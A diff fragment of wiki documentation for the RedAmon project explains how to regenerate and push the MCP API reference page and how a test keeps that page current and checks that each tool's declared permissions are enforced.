+cd ../redamon.wiki
+git add MCP-API-Reference.md
+git commit -m "docs: regenerate MCP API reference"
+git push
+```
+
+**You cannot forget it.** The same file, `webapp/src/lib/mcp/apiReference.test.ts`, runs with the normal webapp tests (`npm run test`, and `./redamon.sh test`). It renders the page in memory and compares it with the wiki file. If they differ, the test fails with `MCP-API-Reference.md is stale: run npm run docs:mcp in webapp/`. On a checkout without the wiki there is nothing to compare, so that one check is reported as skipped, not passed.
+
+The test also keeps the permissions on the page honest. It calls every tool through a real MCP client with each declared permission taken away and checks the call is refused naming that permission, and that the declared permissions are enough. A permission written in the page but not enforced in the code, or the other way round, fails the test before it can be documented.
+
+The copy on [redamon.org/docs](https://www.redamon.org/docs) is refreshed from the wiki separately, like every other page.
+
+---
+
+## Related pages
+
+- [MCP API Reference](MCP-API-Reference): every tool, argument and permission, generated from the server
+- [MCP Tool Plugins](MCP-Tool-Plugins): the outbound direction
+- [Attack Surface Graph](Attack-Surface-Graph): what the graph tools query
+- [Scan Timeline](Scan-Timeline): versions, and what `new` vs `overwrite` means
+- [Global Settings](Global-Settings): where the MCP Server tab lives
